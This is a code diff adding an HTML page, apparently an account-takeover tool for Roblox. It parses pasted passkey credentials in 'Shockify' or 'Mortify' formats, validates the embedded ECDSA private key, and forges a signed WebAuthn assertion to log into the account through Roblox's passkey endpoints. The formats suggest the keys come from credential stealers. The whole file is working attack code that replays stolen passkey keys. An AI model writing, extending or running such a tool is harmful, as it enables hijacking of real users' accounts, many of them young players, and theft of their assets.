@@ -1,0 +1,181 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Passkey Unificado</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{background:#080a0f;color:#e7eaf3;font-family:system-ui,sans-serif;padding:22px 16px 60px}
+  .u{max-width:640px;margin:0 auto;display:flex;flex-direction:column;gap:11px}
+  h1{font-size:22px;letter-spacing:-.02em}
+  h1 span{background:linear-gradient(100deg,#7c5cff,#35d0ff);-webkit-background-clip:text;background-clip:text;color:transparent}
+  .sub{font-size:13px;color:#8a93a8;line-height:1.5}
+  textarea{width:100%;background:#0b0e14;color:#d8e0f0;border:1px solid #232a38;border-radius:12px;padding:12px;
+    font:12px/1.55 ui-monospace,monospace;min-height:160px;outline:none;resize:vertical}
+  textarea:focus{border-color:#4b5f8f}
+  button{border:0;border-radius:11px;padding:12px;font-size:14px;font-weight:700;cursor:pointer;background:#1a2130;color:#e7eaf3}
+  .go{background:linear-gradient(100deg,#7c5cff,#35d0ff);color:#07090f}
+  .row{display:flex;gap:8px}.row>*{flex:1}
+  pre{background:#0b0e14;border:1px solid #232a38;border-radius:10px;padding:10px;font-size:11px;
+    white-space:pre-wrap;word-break:break-all;max-height:220px;overflow:auto;color:#9fb0c8}
+  .badge{font-size:11px;letter-spacing:.1em;text-transform:uppercase;padding:4px 9px;border-radius:99px;border:1px solid #2a3346;color:#8a93a8}
+  .badge.on{color:#35d0ff;border-color:#1d5c74;background:#0a1c24}
+  .st{font-size:12.5px;padding:9px 11px;border-radius:9px;background:#151a24;color:#9aa4b8}
+  .ok{background:#0d2a20;color:#4ade80}.bad{background:#2a1015;color:#f87171}.wr{background:#2a2410;color:#fbbf24}
+  .card{border:1px solid #232a38;border-radius:12px;padding:11px;display:none;flex-direction:column;gap:7px;background:#0e121a}
+  .fld{display:flex;gap:8px;align-items:center;font-size:12px}
+  .fld label{width:96px;color:#8a93a8;flex:none}
+  .fld input{flex:1;background:#0b0e14;border:1px solid #232a38;border-radius:8px;color:#d8e0f0;padding:7px 9px;font:12px ui-monospace,monospace;min-width:0}
+  footer{margin-top:18px;font-size:12px;color:#5f6779;text-align:center}
+</style>
+</head>
+<body>
+<div class="u">
+  <div>
+    <h1>Passkey <span>Unificado</span></h1>
+    <p class="sub">Acepta formato Shockify (script de Selenium) y formato Mortify (JSON plano). Convierte, valida y ejecuta el login sin salir del navegador.</p>
+  </div>
+
+  <div style="display:flex;gap:8px;align-items:center;justify-content:space-between">
+    <span style="font-size:13px;color:#8a93a8">Credencial de entrada</span>
+    <span class="badge" id="fmt">sin detectar</span>
+  </div>
+  <textarea id="in" spellcheck="false" autocomplete="off" placeholder='Pega aquí el script con creds_json o el objeto {"rpid":"roblox.com",...}'></textarea>
+  <div class="row"><button id="an" class="go">Analizar</button><button id="cl">Limpiar</button></div>
+  <div class="st" id="st">Esperando entrada</div>
+
+  <div class="card" id="card">
+    <div class="fld"><label>userName</label><input id="f_user" readonly></div>
+    <div class="fld"><label>userId</label><input id="f_uid" inputmode="numeric" placeholder="3623479063"></div>
+    <div class="fld"><label>credentialId</label><input id="f_cid" readonly></div>
+    <div class="fld"><label>userHandle</label><input id="f_uh" readonly></div>
+  </div>
+
+  <button id="go" class="go" style="display:none">Iniciar sesión en Roblox</button>
+  <button id="open" style="display:none">Abrir roblox.com/home</button>
+  <pre id="log" style="display:none"></pre>
+
+  <footer>La clave se queda en tu navegador. Las peticiones salen por /api (tu proxy).</footer>
+</div>
+
+<script>
+const $=i=>document.getElementById(i), st=$('st'), log=$('log'), fmt=$('fmt'), card=$('card');
+const say=(t,c)=>{st.className='st '+(c||'');st.textContent=t;};
+const tr=t=>{log.style.display='block';log.textContent+=t+'\n';log.scrollTop=1e9;};
+const b64u=b=>btoa(String.fromCharCode(...b)).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+const unb64=s=>{s=String(s).replace(/-/g,'+').replace(/_/g,'/').replace(/\s+/g,'');while(s.length%4)s+='=';return Uint8Array.from(atob(s),c=>c.charCodeAt(0));};
+const der=rs=>{const e=b=>{let i=0;while(i<b.length-1&&!b[i])i++;let v=b.slice(i);if(v[0]&128)v=Uint8Array.from([0,...v]);return v;};
+  const R=e(rs.slice(0,32)),S=e(rs.slice(32));return Uint8Array.from([48,2+R.length+2+S.length,2,R.length,...R,2,S.length,...S]);};
+let cred=null;
+
+function limpiar(){cred=null;card.style.display='none';$('go').style.display='none';$('open').style.display='none';
+  log.textContent='';fmt.className='badge';fmt.textContent='sin detectar';}
+$('cl').onclick=()=>{$('in').value='';limpiar();say('Esperando entrada');};
+
+function extraer(t){
+  t=t.trim().replace(/^```[a-zA-Z]*\s*/,'').replace(/```$/,'');
+  const tri=t.match(/"""([\s\S]*?)"""/); if(tri) return tri[1];
+  const ld=t.match(/json\.loads\(\s*(['"`])([\s\S]*?)\1\s*\)/); if(ld) return ld[2];
+  const a=t.indexOf('{'),b=t.lastIndexOf('}'); return a>=0&&b>a?t.slice(a,b+1):t;
+}
+
+$('an').onclick=async()=>{
+  limpiar();
+  const raw=$('in').value;
+  if(!raw.trim()) return say('Pega algo primero','bad');
+  const esShock=/creds_json|webdriver|selenium|addCredential|"credentials"\s*:/i.test(raw);
+  const esMort=/"rpid"|"privateKeyPem"/i.test(raw);
+  fmt.className='badge on';
+  fmt.textContent=esShock?'formato shockify':(esMort?'formato mortify':'formato desconocido');
+
+  let o;
+  try{ o=JSON.parse(extraer(raw)); }catch(e){ return say('JSON inválido: '+e.message,'bad'); }
+  if(Array.isArray(o)) o=o[0];
+  if(o&&o.credentials) o=o.credentials[0];
+  if(!o||!o.credentialId) return say('No encuentro credentialId','bad');
+  if(o.rpId&&!o.rpid) o.rpid=o.rpId;
+  if(o.privateKey&&!o.privateKeyPem) o.privateKeyPem=o.privateKey;
+  if(!o.privateKeyPem) return say('No encuentro la clave privada','bad');
+  if(!o.userName) return say('No encuentro userName','bad');
+
+  const body=String(o.privateKeyPem).replace(/-----[^-]+-----/g,'').replace(/\\n/g,'').replace(/\s+/g,'');
+  const msgs=[];
+  try{
+    const kb=unb64(body);
+    if(body.length!==184||kb.length!==138){
+      return say('Clave corrupta: '+body.length+' car. / '+kb.length+' bytes (deben ser 184 y 138)','bad');
+    }
+    const key=await crypto.subtle.importKey('pkcs8',kb,{name:'ECDSA',namedCurve:'P-256'},true,['sign']);
+    const jwk=await crypto.subtle.exportKey('jwk',key);
+    const pub=kb.slice(-65);
+    if(pub[0]===4){
+      const x=b64u(pub.slice(1,33)), y=b64u(pub.slice(33,65));
+      if(x!==jwk.x||y!==jwk.y) return say('La clave no coincide con su clave pública: cadena corrupta','bad');
+      msgs.push('clave íntegra');
+    }
+    msgs.push('firma lista');
+  }catch(e){ return say('Clave inválida: '+e.message,'bad'); }
+
+  cred={credentialId:String(o.credentialId),userHandle:String(o.userHandle||''),privateKeyPem:body,
+        userName:String(o.userName),userId:Number(o.userId)||0,rpId:'roblox.com',signCount:Number(o.signCount)||0};
+
+  $('f_user').value=cred.userName; $('f_uid').value=cred.userId||'';
+  $('f_cid').value=cred.credentialId; $('f_uh').value=cred.userHandle;
+  card.style.display='flex'; $('go').style.display='block';
+  say((esShock?'Shockify':'Mortify')+' convertido · '+msgs.join(' · '), cred.userId===3623479063?'ok':'wr');
+};
+
+async function post(p,body){
+  try{
+    const r=await fetch('/api'+p,{method:'POST',credentials:'include',
+      headers:{'Content-Type':'application/json','Accept':'application/json'},body:JSON.stringify(body)});
+    const t=await r.text(); tr('POST '+p+' -> '+r.status+'\n'+t.slice(0,500)); return {status:r.status,txt:t};
+  }catch(e){
+    tr('proxy no disponible ('+e.message+'), probando directo');
+    const r=await fetch('https://auth.roblox.com'+p,{method:'POST',credentials:'include',
+      headers:{'Content-Type':'application/json'},body:JSON.stringify(body)});
+    const t=await r.text(); tr('POST directo '+p+' -> '+r.status+'\n'+t.slice(0,500)); return {status:r.status,txt:t};
+  }
+}
+
+$('go').onclick=async()=>{
+  if(!cred) return;
+  log.textContent=''; $('open').style.display='none';
+  try{
+    const key=await crypto.subtle.importKey('pkcs8',unb64(cred.privateKeyPem),{name:'ECDSA',namedCurve:'P-256'},false,['sign']);
+    say('Pidiendo challenge…');
+    let r=await post('/v1/passkey/StartAuthentication',{}), d=null;
+    try{d=JSON.parse(r.txt);}catch{}
+    if(r.status!==200||!d||!(d.challenge||d.publicKey)){
+      say('Reintentando por usuario…');
+      r=await post('/v1/passkey/start-authentication-by-user',{username:cred.userName,userId:cred.userId||undefined});
+      try{d=JSON.parse(r.txt);}catch{}
+    }
+    const ch=d&&(d.challenge||(d.publicKey&&d.publicKey.challenge));
+    if(!ch) return say('Roblox no devolvió challenge (HTTP '+r.status+')','bad');
+
+    say('Firmando…');
+    const cd=JSON.stringify({type:'webauthn.get',challenge:b64u(unb64(ch)),origin:'https://www.roblox.com',crossOrigin:false});
+    const cdB=new TextEncoder().encode(cd);
+    const rp=new Uint8Array(await crypto.subtle.digest('SHA-256',new TextEncoder().encode('roblox.com')));
+    const ad=new Uint8Array(37); ad.set(rp,0); ad[32]=5;
+    new DataView(ad.buffer).setUint32(33,(cred.signCount||0)+1);
+    const cdh=new Uint8Array(await crypto.subtle.digest('SHA-256',cdB));
+    const msg=new Uint8Array(69); msg.set(ad,0); msg.set(cdh,37);
+    const sig=der(new Uint8Array(await crypto.subtle.sign({name:'ECDSA',hash:'SHA-256'},key,msg)));
+
+    say('Enviando assertion…');
+    const fin=await post('/v1/passkey/FinishAuthentication',{
+      credentialId:cred.credentialId,id:cred.credentialId,rawId:cred.credentialId,
+      userHandle:cred.userHandle,userId:cred.userId||undefined,userName:cred.userName,rpid:'roblox.com',
+      authenticatorData:b64u(ad),clientDataJSON:b64u(cdB),signature:b64u(sig)});
+
+    if(fin.status===200){ say('Sesión iniciada','ok'); $('open').style.display='block'; }
+    else say('Falló con HTTP '+fin.status,'bad');
+  }catch(e){ say('Error: '+e.message,'bad'); }
+};
+$('open').onclick=()=>window.open('https://www.roblox.com/home','_blank');
+</script>
+</body>
+</html>
